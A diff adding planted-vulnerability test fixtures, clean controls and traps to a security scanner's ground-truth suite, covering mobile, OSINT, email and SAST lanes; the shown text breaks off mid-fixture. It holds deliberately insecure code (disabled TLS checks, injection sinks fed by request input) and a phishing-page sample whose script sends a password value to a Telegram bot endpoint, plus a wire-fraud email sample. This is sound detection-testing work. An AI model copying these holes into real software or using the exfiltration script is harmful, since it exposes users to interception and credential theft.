@@ -3943,6 +3943,911 @@ TRAPS.extend([
 
 
 
+# ------------------------------------------------------- Wave 7 GT lift
+# Thinnest lanes at base 73714a4 (763 planted / 28 lanes): mobile,
+# osint_defense, email_security and sast_whitebox at 14 each.  Each
+# gets mutated-variant bundles (different values/shapes/languages than
+# the lane-test fixtures) with exact check_id expectations written
+# from the planted issues, an extra hardened clean control, and three
+# traps.  SAST depth is per language/flow: the same family planted in
+# Python, JS, Go, Java and PHP is five distinct taint flows.  The
+# first run of these bundles exposed real misses fixed additively in
+# this lane: SAST JS LDAP/XXE, Go/Java template, Java code/NoSQL/SSRF
+# (dotted URL), PHP XPath/NoSQL arrow receivers; mobile empty
+# trust-manager callbacks + always-true hostname verifier; OSINT
+# DMARC pct>100; email structured banner/cleartext-mailbox/
+# everyone-mention fields and "password is <value>" chat messages.
+
+
+def _w7_mobile_files(files):
+    import tempfile
+
+    def run():
+        from app.mobile import analyze_mobile_artifact
+        with tempfile.TemporaryDirectory() as tmp:
+            for name, content in files.items():
+                target = Path(tmp, name)
+                target.parent.mkdir(parents=True, exist_ok=True)
+                if isinstance(content, bytes):
+                    target.write_bytes(content)
+                else:
+                    target.write_text(content, encoding="utf-8")
+            return _findings(analyze_mobile_artifact(tmp))
+
+    return run
+
+
+_W7_MOBILE_CODE = {
+    "Main.java": """
+public class Main {
+  BiometricPrompt prompt;
+  void setup(WebView w) {
+    w.getSettings().setJavaScriptEnabled(true);
+    w.getSettings().setAllowFileAccess(true);
+    w.getSettings().setMixedContentMode(
+        WebSettings.MIXED_CONTENT_ALWAYS_ALLOW);
+    w.setWebViewClient(new WebViewClient() {
+      public void onReceivedSslError(WebView v, SslErrorHandler h,
+                                     SslError e) { h.proceed(); }
+    });
+    String url = getIntent().getStringExtra("url");
+    w.loadUrl(url);
+  }
+  void crypto() throws Exception {
+    Cipher c1 = Cipher.getInstance("AES");
+    IvParameterSpec iv =
+        new IvParameterSpec("0123456789abcdef".getBytes());
+    SecretKeySpec key =
+        new SecretKeySpec("0123456789abcdef".getBytes(), "AES");
+    MessageDigest md = MessageDigest.getInstance("SHA-1");
+    SecureRandom rnd = new SecureRandom(); rnd.setSeed(7L);
+    KeyPairGenerator kpg = KeyPairGenerator.getInstance("RSA");
+    kpg.initialize(1024);
+    Realm realm = Realm.getDefaultInstance();
+    view.setFilterTouchesWhenObscured(false);
+    X509TrustManager tm = new X509TrustManager() {
+      public void checkServerTrusted(X509Certificate[] c, String a) {}
+      public void checkClientTrusted(X509Certificate[] c, String a) {}
+      public X509Certificate[] getAcceptedIssuers() {
+        return new X509Certificate[0]; }
+    };
+    HostnameVerifier hv = (hostname, session) -> true;
+  }
+  void store(SharedPreferences p) {
+    p.edit().putString("session_token", "x").apply();
+    clip.setPrimaryClip(ClipData.newPlainText("password", pw));
+    Log.d("auth", "token=" + authToken);
+  }
+  void bio() { prompt.authenticate(info); }
+}
+""",
+    "Store.swift": """
+let attrs: [String: Any] =
+    [kSecAttrAccessible as String: kSecAttrAccessibleAlways]
+UserDefaults.standard.set(token, forKey: "auth_token")
+let protection = FileProtectionType.none
+""",
+}
+
+_W7_MOBILE_MANIFEST = {
+    "AndroidManifest.xml": """<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    package="com.example.w7">
+ <uses-sdk android:minSdkVersion="26" android:targetSdkVersion="34"/>
+ <permission android:name="com.example.w7.WEAK"
+     android:protectionLevel="normal"/>
+ <application android:debuggable="false" android:allowBackup="false"
+     android:usesCleartextTraffic="false" android:testOnly="true"
+     android:requestLegacyExternalStorage="true">
+  <activity android:name=".MainActivity" android:exported="true">
+    <intent-filter>
+      <action android:name="android.intent.action.MAIN"/>
+      <category android:name="android.intent.category.LAUNCHER"/>
+    </intent-filter>
+  </activity>
+  <activity android:name=".LinkActivity" android:exported="true">
+    <intent-filter>
+      <action android:name="android.intent.action.VIEW"/>
+      <category android:name="android.intent.category.BROWSABLE"/>
+      <category android:name="android.intent.category.DEFAULT"/>
+      <data android:scheme="https" android:host="*.example.com"
+            android:pathPrefix="/"/>
+    </intent-filter>
+    <intent-filter>
+      <action android:name="android.intent.action.VIEW"/>
+      <category android:name="android.intent.category.BROWSABLE"/>
+      <data android:scheme="http" android:host="example.com"/>
+    </intent-filter>
+  </activity>
+  <service android:name=".SyncService" android:exported="true"/>
+  <receiver android:name=".BootReceiver" android:exported="true"/>
+  <provider android:name=".DataProvider"
+      android:authorities="com.example.w7.data" android:exported="true"
+      android:readPermission="com.example.w7.READ"
+      android:grantUriPermissions="true"/>
+ </application>
+</manifest>""",
+    "network_security_config.xml": """<?xml version="1.0" encoding="utf-8"?>
+<network-security-config>
+  <base-config cleartextTrafficPermitted="true">
+    <trust-anchors>
+      <certificates src="user" overridePins="true"/>
+      <certificates src="system"/>
+    </trust-anchors>
+  </base-config>
+</network-security-config>""",
+}
+
+
+def _w7_mobile_bundle():
+    def run():
+        from app.mobile import analyze_mobile_artifact
+        from tests.test_wave3_mobile import MANIFEST_CLEAN, build_dex
+        import tempfile
+        import zipfile
+        with tempfile.TemporaryDirectory() as tmp:
+            apk = Path(tmp) / "w7.apk"
+            with zipfile.ZipFile(apk, "w") as zf:
+                zf.writestr("AndroidManifest.xml", MANIFEST_CLEAN)
+                zf.writestr(
+                    "classes.dex", build_dex(
+                        protos=[("V", "V", [])],
+                        methods=[
+                            ("Ldalvik/system/DexClassLoader;", 0, "<init>"),
+                            ("Landroid/telephony/TelephonyManager;", 0,
+                             "getDeviceId"),
+                            ("Landroid/telephony/SmsManager;", 0,
+                             "sendTextMessage"),
+                        ],
+                        class_defs=[("Lcom/example/w7/App;", 1,
+                                     "Ljava/lang/Object;", None)]))
+                zf.writestr(
+                    "assets/index.android.bundle",
+                    "var __DEV__=true; "
+                    "fetch('http://localhost:8081/index.bundle');")
+                zf.writestr("assets/main.jsbundle.map",
+                            '{"version":3,"sources":["App.tsx"]}')
+                zf.writestr(
+                    "res/xml/config.xml",
+                    '<?xml version="1.0"?>'
+                    '<widget id="com.example.w7" version="1.0.0">'
+                    '<access origin="*"/>'
+                    '<allow-navigation href="*"/></widget>')
+                zf.writestr("assets/www/index.html",
+                            "<html><head></head><body>hi</body></html>")
+                zf.writestr(
+                    "build.gradle",
+                    "dependencies {\n"
+                    "  implementation 'com.google.code.gson:gson:2.8.5'\n"
+                    "  implementation 'com.appsflyer:af-android-sdk:6.3.0'\n"
+                    "}\n")
+            return _findings(analyze_mobile_artifact(str(apk)))
+
+    return run
+
+
+_W7_OSINT_BAD = {
+    "owned_domains": ["corp.example"],
+    "candidate_domains": ["c0rp.example", "corp-secure-login.example"],
+    "files": [".git/HEAD", ".env.production", "db-dump.sql.gz",
+              "public_html/16shop/config.php",
+              "public_html/results.txt", "public_html/antibot.php",
+              "public_html/microsoft-login/verify.php", "index.html"],
+    "pages": [{"name": "login.html",
+               "host": "login-corp.example.invalid",
+               "html": (
+                   "<html><body>"
+                   '<img src="https://corp.example/logo.png">'
+                   '<form action="https://collect.example.invalid/post.php"'
+                   ' method="get">'
+                   '<input name="user">'
+                   '<input type="password" name="pass">'
+                   '<input name="cc-number"><input name="otp"></form>'
+                   "<script>fetch('https://api.telegram.org/bot123456:"
+                   "FAKEFAKEFAKE/sendMessage',{method:'POST',body:"
+                   "document.querySelector('input[type=password]').value});"
+                   "eval(atob('aGVsbG8='));</script>"
+                   "</body></html>")}],
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": "v=spf1 ip4:0.0.0.0/0 ptr ?all"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": "v=spf1 -all"},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": ("v=DMARC1; p=quarantine; pct=50; sp=none; "
+                           "adkim=r; aspf=r; "
+                           "rua=mailto:reports@other.example.invalid")},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": "v=DMARC1; p=reject"},
+                {"type": "TXT", "name": "sel._domainkey.corp.example",
+                 "value": "k=rsa; t=y; h=sha1; p=QUJD"},
+                {"type": "TXT", "name": "default._bimi.corp.example",
+                 "value": "v=BIMI1; l=http://corp.example/logo.svg"},
+                {"type": "TXT", "name": "_mta-sts.corp.example",
+                 "value": "v=STSv1"},
+                {"type": "TXT", "name": "_smtp._tls.corp.example",
+                 "value": "v=TLSRPTv1"},
+            ],
+            "mta_sts_policy": {"mode": "testing", "max_age": 3600}},
+    "texts": [
+        "Team directory (internal)\n"
+        "Alice Smith - Chief Executive Officer\n"
+        "Bob Jones, Finance Director\n"
+        "Carol White - IT Administrator\n"
+        "Dave Brown - Help Desk Manager\n"
+        "Contact: alice.smith@corp.example, bob.jones@corp.example, "
+        "carol.white@corp.example, dave.brown@corp.example, "
+        "support@corp.example\n"
+        "Internal wiki at wiki.corp.internal and vpn-gw01.corp.local, "
+        "file server fs01.corp.internal (10.4.5.6). "
+        "Codename: Bluefin. Author: Alice Smith. "
+        "Last-Modified-By: Bob Jones.\n"],
+}
+
+_W7_OSINT_DNS2 = {
+    "owned_domains": ["corp.example"],
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": "v=spf1 include:vendor.example.invalid ~all"},
+                {"type": "TXT", "name": "vendor.example.invalid",
+                 "value": "v=spf1 +all"},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": "v=DMARC1; p=bogus; pct=250"},
+                {"type": "TXT", "name": "old._domainkey.corp.example",
+                 "value": "v=DKIM1; k=rsa; p="},
+                {"type": "TXT", "name": "default._bimi.corp.example",
+                 "value": "v=BIMI1; a=https://corp.example/vmc.pem"},
+            ]},
+}
+
+_W7_OSINT_CLEAN = {
+    "owned_domains": ["corp.example"],
+    "candidate_domains": ["unrelated-site.org", "login.corp.example"],
+    "files": ["index.html", "about.html", "css/site.css"],
+    "pages": [{"name": "login.html", "host": "corp.example",
+               "html": ('<html><body><img src="/assets/logo.png">'
+                        '<form action="/login" method="post">'
+                        '<input name="user" autocomplete="username">'
+                        '<input type="password" name="pass" '
+                        'autocomplete="current-password">'
+                        "</form></body></html>")}],
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": "v=spf1 include:_spf.corp.example -all"},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": ("v=DMARC1; p=reject; sp=reject; pct=100; "
+                           "adkim=s; aspf=s; "
+                           "rua=mailto:dmarc@corp.example")},
+                {"type": "TXT", "name": "sel._domainkey.corp.example",
+                 "value": "v=DKIM1; k=rsa; p=" + "A" * 400},
+                {"type": "TXT", "name": "default._bimi.corp.example",
+                 "value": ("v=BIMI1; l=https://corp.example/logo.svg; "
+                           "a=https://corp.example/vmc.pem")},
+                {"type": "TXT", "name": "_mta-sts.corp.example",
+                 "value": "v=STSv1; id=20261231"},
+                {"type": "TXT", "name": "_smtp._tls.corp.example",
+                 "value": "v=TLSRPTv1; rua=mailto:tlsrpt@corp.example"},
+            ],
+            "mta_sts_policy": ("version: STSv1\nmode: enforce\n"
+                               "mx: mail.corp.example\nmax_age: 604800\n")},
+    "texts": ["Contact support@corp.example or sales@corp.example "
+              "for help. See https://corp.example/about"],
+}
+
+_W7_EMAIL_BAD = {
+    "owned_domains": ["corp.example"],
+    "mail_server": {
+        "hostname": "mail.corp.example", "open_relay": True,
+        "mynetworks": "0.0.0.0/0", "starttls": False,
+        "smtpd_tls_security_level": "none",
+        "smtpd_tls_protocols": "SSLv3, TLSv1, TLSv1.2",
+        "smtpd_tls_ciphers": "EXPORT:NULL:RC4:DES:MD5:HIGH",
+        "auth_mechanisms": "PLAIN LOGIN", "smtpd_tls_auth_only": False,
+        "vrfy_enabled": True, "expn_enabled": True,
+        "tls_certificate_expired": True,
+        "tls_certificate_self_signed": True,
+        "banner": "220 mail.corp.example ESMTP Postfix 3.5.9",
+        "imap_cleartext": True,
+        "dkim_signing": False, "dkim_key_bits": 512,
+        "dkim_selector": "default",
+        "mta_sts": False, "tls_rpt": False, "bimi": False},
+    "dns": {"domain": "corp.example", "inventory_complete": True,
+            "records": [
+                {"type": "MX", "name": "corp.example",
+                 "value": "10 mail.corp.example"},
+                {"type": "TXT", "name": "corp.example",
+                 "value": ("v=spf1 include:a.example.invalid "
+                           "include:b.example.invalid "
+                           "include:c.example.invalid "
+                           "include:d.example.invalid "
+                           "include:e.example.invalid "
+                           "include:f.example.invalid "
+                           "include:g.example.invalid "
+                           "include:h.example.invalid "
+                           "include:i.example.invalid "
+                           "include:j.example.invalid "
+                           "include:k.example.invalid +all")},
+                {"type": "TXT", "name": "_dmarc.corp.example",
+                 "value": "v=DMARC1; p=none"},
+                {"type": "TXT",
+                 "name": "default._domainkey.corp.example",
+                 "value": "v=DKIM1; k=rsa; p=QUJD", "key_bits": 512}]},
+    "messages": [
+        ("Return-Path: <bounce@bulk-sender.invalid>\n"
+         "Received: from unknown ([185.220.1.2]) by mx.corp.example "
+         "with SMTP; Mon, 01 Dec 2025 10:00:00 +0000\n"
+         "Received: from mail.evil.invalid (mail.evil.invalid "
+         "[185.220.1.2]) by relay.example with ESMTP id abc; "
+         "Mon, 01 Dec 2025 12:30:00 +0000\n"
+         "Authentication-Results: mx.corp.example; spf=fail "
+         "smtp.mailfrom=bulk-sender.invalid; dkim=fail "
+         "header.d=corp.example; dmarc=fail header.from=corp.example\n"
+         "DKIM-Signature: v=1; a=rsa-sha256; d=other.invalid; "
+         "s=default; h=from:to:subject; bh=abc=; b=def=\n"
+         'From: "Chief Executive <ceo@corp.example>" '
+         "<ceo@c0rp.example>\n"
+         "Sender: assistant@other.invalid\n"
+         "Reply-To: ceo.personal@freemail.example\n"
+         "To: finance@corp.example\n"
+         "Subject: Urgent wire transfer\n"
+         "Date: Thu, 01 Jan 2026 09:00:00 +0000\n\n"
+         "Please process an urgent wire transfer to a new vendor "
+         "bank account right away. Keep this confidential and do "
+         "not tell anyone. I am in a meeting.\n"),
+        ("From: a@corp.example\nFrom: b@corp.example\n"
+         "To: c@corp.example\nSubject: hi\n"
+         "Message-ID: not-a-valid-id\n"
+         "Message-ID: <x@corp.example>\n"
+         "Date: not-a-date\n\nbody\n"),
+    ],
+    "chat": {
+        "platform": "slack", "external_guest_access": True,
+        "retention_enabled": False, "ediscovery_enabled": False,
+        "audit_log_enabled": False, "everyone_mention": True,
+        "channels": [{"name": "finance-passwords",
+                      "visibility": "public", "members": 240,
+                      "external_members": 12,
+                      "topic": "shared credentials"}],
+        "webhooks": ["https://hooks.slack.com/services/T00000000/"
+                     "B00000000/XXXXXXXXXXXXXXXXXXXXXXXX"],
+        "bot_token": "xoxb-0000000000-FAKEFAKEFAKE",
+        "public_invite_link": "https://discord.gg/AbCd1234",
+        "messages": [{"channel": "general",
+                      "text": "the deploy password is hunter2FAKE ok"}]},
+}
+
+_W7_EMAIL_CLEAN = {
+    "owned_domains": ["corp.example"],
+    "mail_server": {
+        "hostname": "mail.corp.example", "open_relay": False,
+        "mynetworks": "127.0.0.0/8, 10.20.0.0/16", "starttls": True,
+        "smtpd_tls_security_level": "encrypt",
+        "smtpd_tls_protocols": "!SSLv2, !SSLv3, !TLSv1, !TLSv1.1",
+        "smtpd_tls_ciphers": "HIGH:!aNULL:!MD5",
+        "auth_mechanisms": "PLAIN LOGIN", "smtpd_tls_auth_only": True,
+        "vrfy_enabled": False, "expn_enabled": False,
+        "banner": "220 mail.corp.example ESMTP ready",
+        "mta_sts": True, "tls_rpt": True, "bimi": True},
+    "chat": {
+        "platform": "slack", "external_guest_access": False,
+        "retention_enabled": True, "retention_days": 365,
+        "ediscovery_enabled": True, "audit_log_enabled": True,
+        "everyone_mention": False,
+        "channels": [{"name": "finance", "visibility": "private",
+                      "members": 12, "external_members": 0}],
+        "messages": [{"channel": "general",
+                      "text": "password is required for the VPN, "
+                              "see the policy page"}]},
+}
+
+
+def _w7_sast(files):
+    from app.sast_whitebox import analyze_sast
+    return lambda: _findings(analyze_sast(files))
+
+
+_W7_SAST_PY = {"views2.py": """
+from flask import request
+import yaml
+API_KEY = "FAKEFAKEFAKEFAKE1234"
+def v(tree, resp):
+    q = request.args.get("q")
+    tree.xpath("//user[@name='" + q + "']")
+    resp.headers["X-Custom"] = q
+    yaml.load(request.data)
+    obj = eval(request.args.get("expr"))
+    return resp
+"""}
+
+_W7_SAST_JS = {"app2.js": """
+app.post('/x', (req, res) => {
+  eval(req.body.code);
+  require(req.query.mod);
+  res.setHeader("X-Custom", req.query.v);
+  User.find({$where: req.query.q});
+  document.write(req.query.html);
+  const o = unserialize(req.cookies.data);
+  ldapClient.search("dc=ex",
+      {filter: "(uid=" + req.query.uid + ")"}, cb);
+  libxmljs.parseXml(req.body);
+});
+"""}
+
+_W7_SAST_GO = {"main2.go": """
+package main
+import ("net/http"; "text/template")
+func h(w http.ResponseWriter, r *http.Request) {
+  q := r.FormValue("q")
+  w.Header().Set("X-Custom", q)
+  t := template.Must(template.New("x").Parse(q))
+  _ = t
+  http.NewRequest("GET", q, nil)
+}
+"""}
+
+_W7_SAST_JAVA = {"C2.java": """
+public class C2 {
+  void h(HttpServletRequest request, HttpServletResponse response)
+      throws Exception {
+    String q = request.getParameter("q");
+    ctx.search("dc=ex", "(uid=" + q + ")", null);
+    xpath.evaluate("//user[@name='" + q + "']", doc);
+    documentBuilder.parse(request.getInputStream());
+    new java.net.URL(q).openStream();
+    response.setHeader("X-Custom", q);
+    engine.eval(q);
+    velocity.evaluate(ctx2, writer, "t", q);
+    mongoCollection.find(new Document("$where", q));
+  }
+}
+"""}
+
+_W7_SAST_PHP = {"index2.php": """<?php
+$q = $_GET['q'];
+ldap_search($link, "dc=ex", "(uid=" . $q . ")");
+$xml->xpath("//user[@name='" . $q . "']");
+eval($q);
+$twig->createTemplate($q);
+header("X-Custom: " . $q);
+$coll->findOne(array('$where' => $q));
+"""}
+
+_W7_SAST_FLOW = {"flow.py": """
+from flask import request
+def run_query(cur, name):
+    cur.execute("SELECT * FROM t WHERE n='" + name + "'")
+def view(cur):
+    run_query(cur, request.args.get('n'))
+    y = 'safe'
+    if request.args.get('flag'):
+        y = request.args.get('y')
+    cur.execute('SELECT ' + y)
+"""}
+
+PLANTED.extend([
+    PlantedCase("mobile", "wave7-code-webview-crypto-storage",
+                _w7_mobile_files(_W7_MOBILE_CODE),
+                tuple(_exp(cid) for cid in (
+                    "mobile.webview.ssl_error_proceed",
+                    "mobile.webview.mixed_content_always_allow",
+                    "mobile.webview.file_access_enabled",
+                    "mobile.webview.javascript_enabled",
+                    "mobile.webview.intent_url_load",
+                    "mobile.crypto.bare_aes_ecb_default",
+                    "mobile.crypto.static_iv",
+                    "mobile.crypto.hardcoded_key_material",
+                    "mobile.crypto.weak_digest",
+                    "mobile.crypto.weak_random",
+                    "mobile.crypto.small_rsa_key",
+                    "mobile.storage.plaintext_sensitive_preference",
+                    "mobile.storage.clipboard_sensitive",
+                    "mobile.storage.log_sensitive",
+                    "mobile.storage.unencrypted_database",
+                    "mobile.storage.keychain_always_accessible",
+                    "mobile.storage.file_protection_none",
+                    "mobile.platform.tapjacking_filter_disabled",
+                    "mobile.auth.biometric_not_crypto_bound",
+                )) + (
+                    ("empty trust-manager callbacks",
+                     ("permissive tls trust manager",)),
+                    ("always-true hostname verifier",
+                     ("hostname verification disabled",)),
+                )),
+    PlantedCase("mobile", "wave7-manifest-deeplink-nsc",
+                _w7_mobile_files(_W7_MOBILE_MANIFEST),
+                tuple(_exp(cid) for cid in (
+                    "mobile.component.provider_partial_permission",
+                    "mobile.deeplink.wildcard_host",
+                    "mobile.deeplink.cleartext_scheme",
+                    "mobile.deeplink.browsable_unprotected",
+                )) + (
+                    ("exported service unguarded",
+                     ("exported service without permission",)),
+                    ("exported receiver unguarded",
+                     ("exported receiver without permission",)),
+                    ("grantUriPermissions on exported provider",
+                     ("granturipermissions",)),
+                    ("normal-protection custom permission",
+                     ("normal protectionlevel",)),
+                    ("testOnly build", ("testonly",)),
+                    ("legacy external storage",
+                     ("legacy external storage",)),
+                    ("NSC trusts user CAs", ("trusts user ca",)),
+                    ("NSC overridePins", ("overridepins",)),
+                    ("NSC base-config cleartext",
+                     ("base-config allows cleartext",)),
+                )),
+    PlantedCase("mobile", "wave7-dex-bundle-cordova-sdk",
+                _w7_mobile_bundle(),
+                tuple(_exp(cid) for cid in (
+                    "mobile.dex.dynamic_code_loading",
+                    "mobile.dex.device_identifier_ref",
+                    "mobile.dex.sensitive_api_ref",
+                    "mobile.bundle.dev_bundle_shipped",
+                    "mobile.bundle.source_map_shipped",
+                    "mobile.cordova.wildcard_access",
+                    "mobile.cordova.missing_csp",
+                    "mobile.sdk.known_vulnerable_version",
+                    "mobile.sdk.outdated_version",
+                ))),
+    PlantedCase("osint_defense", "wave7-kit-page-dns-exposure",
+                _osint(_W7_OSINT_BAD),
+                tuple(_exp(cid) for cid in (
+                    "domain-lookalike", "exposed-sensitive-file",
+                    "phishing-kit-fingerprint", "credential-dump-file",
+                    "harvest-script", "brand-impersonation-path",
+                    "phishing-kit-cluster",
+                    "credential-form-external-post", "credential-form-get",
+                    "sensitive-field-harvest-form",
+                    "credential-exfil-endpoint",
+                    "brand-asset-hotlink-password-form",
+                    "obfuscated-exfil-js",
+                    "spf-overbroad-network", "spf-ptr-mechanism",
+                    "spf-neutral-all", "spf-multiple-records",
+                    "dmarc-multiple-records", "dmarc-pct-partial",
+                    "dmarc-weak-subdomain-policy", "dmarc-external-rua",
+                    "dmarc-relaxed-alignment",
+                    "dkim-weak-key", "dkim-weak-hash",
+                    "dkim-testing-mode", "dkim-missing-version",
+                    "bimi-insecure-logo", "mta-sts-missing-id",
+                    "mta-sts-not-enforcing", "mta-sts-short-max-age",
+                    "tls-rpt-missing-rua",
+                    "email-pattern-exposure", "employee-role-exposure",
+                    "internal-hostname-exposure",
+                    "project-codename-exposure",
+                    "document-metadata-exposure",
+                ))),
+    PlantedCase("osint_defense", "wave7-dns-redirect-include-invalid",
+                _osint(_W7_OSINT_DNS2),
+                tuple(_exp(cid) for cid in (
+                    "spf-softfail-all", "spf-include-plus-all",
+                    "dmarc-invalid-policy", "dmarc-invalid-pct",
+                    "dmarc-missing-rua", "dkim-revoked-key",
+                    "bimi-missing-logo", "bimi-dmarc-not-enforcing",
+                ))),
+    PlantedCase("email_security", "wave7-mail-headers-chat",
+                _email(_W7_EMAIL_BAD),
+                tuple(_exp(cid) for cid in (
+                    "mail-weak-tls-protocol", "mail-weak-tls-cipher",
+                    "mail-tls-cert-expired", "mail-tls-cert-self-signed",
+                    "mail-banner-version-disclosure",
+                    "mail-cleartext-mailbox-protocol",
+                    "mail-dkim-signing-disabled",
+                    "mail-dkim-weak-key-config", "mail-dkim-selector-weak",
+                    "mail-mta-sts-missing-signal",
+                    "mail-tls-rpt-missing-signal",
+                    "mail-bimi-missing-signal",
+                    "spf-plus-all", "spf-too-many-lookups",
+                    "dmarc-p-none", "dmarc-missing-rua",
+                    "dmarc-relaxed-alignment", "dkim-weak-key",
+                    "mta-sts-missing", "tls-rpt-missing", "bimi-missing",
+                    "header-auth-results-failure",
+                    "header-display-name-spoofing",
+                    "header-lookalike-sender-domain",
+                    "header-reply-to-mismatch",
+                    "header-return-path-mismatch",
+                    "header-sender-mismatch",
+                    "header-dkim-domain-mismatch",
+                    "header-missing-message-id", "header-date-anomaly",
+                    "header-received-chain-gap",
+                    "header-duplicate-singleton",
+                    "header-message-id-anomaly",
+                    "header-missing-auth-results", "bec-indicators",
+                    "chat-public-sensitive-channel",
+                    "chat-external-guest-access", "chat-webhook-exposed",
+                    "chat-bot-token-exposed", "chat-public-invite-link",
+                    "chat-everyone-mention",
+                    "chat-retention-discovery-off",
+                    "chat-sensitive-data-in-messages",
+                ))),
+    PlantedCase("sast_whitebox", "wave7-python-xpath-header-yaml",
+                _w7_sast(_W7_SAST_PY),
+                tuple(_exp(cid) for cid in (
+                    "sast.xpath_injection_taint",
+                    "sast.header_injection_taint",
+                    "sast.unsafe_deserialization_taint",
+                    "sast.code_injection_taint",
+                    "sast.hardcoded_secret_handoff"))),
+    PlantedCase("sast_whitebox", "wave7-js-ldap-xxe-dom",
+                _w7_sast(_W7_SAST_JS),
+                tuple(_exp(cid) for cid in (
+                    "sast.code_injection_taint",
+                    "sast.file_inclusion_taint",
+                    "sast.header_injection_taint",
+                    "sast.nosql_injection_taint",
+                    "sast.dom_xss_taint",
+                    "sast.unsafe_deserialization_taint",
+                    "sast.ldap_injection_taint",
+                    "sast.xxe_taint"))),
+    PlantedCase("sast_whitebox", "wave7-go-template-header-ssrf",
+                _w7_sast(_W7_SAST_GO),
+                tuple(_exp(cid) for cid in (
+                    "sast.template_injection_taint",
+                    "sast.header_injection_taint",
+                    "sast.ssrf_taint"))),
+    PlantedCase("sast_whitebox", "wave7-java-engine-velocity-mongo",
+                _w7_sast(_W7_SAST_JAVA),
+                tuple(_exp(cid) for cid in (
+                    "sast.ldap_injection_taint",
+                    "sast.xpath_injection_taint",
+                    "sast.xxe_taint", "sast.ssrf_taint",
+                    "sast.header_injection_taint",
+                    "sast.code_injection_taint",
+                    "sast.template_injection_taint",
+                    "sast.nosql_injection_taint"))),
+    PlantedCase("sast_whitebox", "wave7-php-ldap-xpath-twig",
+                _w7_sast(_W7_SAST_PHP),
+                tuple(_exp(cid) for cid in (
+                    "sast.ldap_injection_taint",
+                    "sast.xpath_injection_taint",
+                    "sast.code_injection_taint",
+                    "sast.template_injection_taint",
+                    "sast.header_injection_taint",
+                    "sast.nosql_injection_taint"))),
+    PlantedCase("sast_whitebox", "wave7-python-interprocedural-branch",
+                _w7_sast(_W7_SAST_FLOW),
+                (_exp("sast.sql_injection_taint", "HIGH"),)),
+])
+
+CLEAN.extend([
+    CleanCase("mobile", "wave7-hardened-code+manifest",
+              _w7_mobile_files({
+                  "AndroidManifest.xml": (
+                      '<?xml version="1.0" encoding="utf-8"?>\n'
+                      '<manifest xmlns:android="http://schemas.android'
+                      '.com/apk/res/android" package="com.example.w7">'
+                      '<uses-sdk android:minSdkVersion="26" '
+                      'android:targetSdkVersion="34"/>'
+                      '<application android:debuggable="false" '
+                      'android:allowBackup="false" '
+                      'android:usesCleartextTraffic="false">'
+                      '<activity android:name=".MainActivity" '
+                      'android:exported="true"><intent-filter>'
+                      '<action android:name="android.intent.action.MAIN"/>'
+                      '<category android:name='
+                      '"android.intent.category.LAUNCHER"/>'
+                      "</intent-filter></activity>"
+                      "</application></manifest>"),
+                  "Main.kt": (
+                      "class Main {\n"
+                      "  fun setup(w: WebView) {\n"
+                      "    w.settings.allowFileAccess = false\n"
+                      "    w.settings.mixedContentMode = "
+                      "WebSettings.MIXED_CONTENT_NEVER_ALLOW\n"
+                      "    w.loadUrl(\"https://example.com/home\")\n"
+                      "  }\n"
+                      "  fun crypto() {\n"
+                      "    val c = Cipher.getInstance("
+                      "\"AES/GCM/NoPadding\")\n"
+                      "    val md = MessageDigest.getInstance("
+                      "\"SHA-256\")\n"
+                      "  }\n"
+                      "  fun bio() { prompt.authenticate(info, "
+                      "BiometricPrompt.CryptoObject(cipher)) }\n"
+                      "}\n"),
+              })),
+    CleanCase("osint_defense", "wave7-bundle-hardened",
+              _osint(_W7_OSINT_CLEAN)),
+    CleanCase("email_security", "wave7-mail-chat-hardened",
+              _email(_W7_EMAIL_CLEAN)),
+    CleanCase("sast_whitebox", "wave7-sanitized-multilang",
+              _w7_sast({
+                  "safe.py": (
+                      "from flask import request\nimport html, sqlite3\n"
+                      "def v(cur):\n"
+                      "    name = request.args.get('name')\n"
+                      "    cur.execute('SELECT * FROM t WHERE n=?', "
+                      "(name,))\n"
+                      "    return '<h1>' + html.escape(name) + '</h1>'\n"),
+                  "safe.js": (
+                      "app.get('/s', (req, res) => {\n"
+                      "  const id = parseInt(req.query.id, 10);\n"
+                      "  db.query('SELECT * FROM t WHERE id=' + id);\n"
+                      "  res.json({ok: true});\n});\n"),
+                  "safe.go": (
+                      "package main\n"
+                      "func h(w http.ResponseWriter, r *http.Request) {\n"
+                      "  u, _ := url.Parse(r.FormValue(\"u\"))\n"
+                      "  _ = u\n}\n"),
+              })),
+])
+
+TRAPS.extend([
+    TrapCase("mobile", "wave7-trust-manager-throws-hostname-checks",
+             _w7_mobile_files({"Tls.java": """
+public class Tls {
+  X509TrustManager tm = new X509TrustManager() {
+    public void checkServerTrusted(X509Certificate[] c, String a)
+        throws CertificateException {
+      if (c == null || c.length == 0) {
+        throw new CertificateException("no chain");
+      }
+      delegate.checkServerTrusted(c, a);
+    }
+    public void checkClientTrusted(X509Certificate[] c, String a)
+        throws CertificateException {
+      delegate.checkClientTrusted(c, a);
+    }
+    public X509Certificate[] getAcceptedIssuers() {
+      return delegate.getAcceptedIssuers(); }
+  };
+  HostnameVerifier hv = (hostname, session) ->
+      hostname.equals("api.example.com");
+}
+"""}),
+             note="trust callbacks delegate/throw; hostname pinned"),
+    TrapCase("mobile", "wave7-verified-applink-guarded-provider",
+             _mobile_manifest(
+                 '<provider android:name=".P"'
+                 ' android:authorities="com.example.gt.p"'
+                 ' android:exported="true"'
+                 ' android:permission="com.example.gt.SIG"/>'
+                 '<activity android:name=".Link" android:exported="true">'
+                 '<intent-filter android:autoVerify="true">'
+                 '<action android:name="android.intent.action.VIEW"/>'
+                 '<category android:name='
+                 '"android.intent.category.BROWSABLE"/>'
+                 '<category android:name='
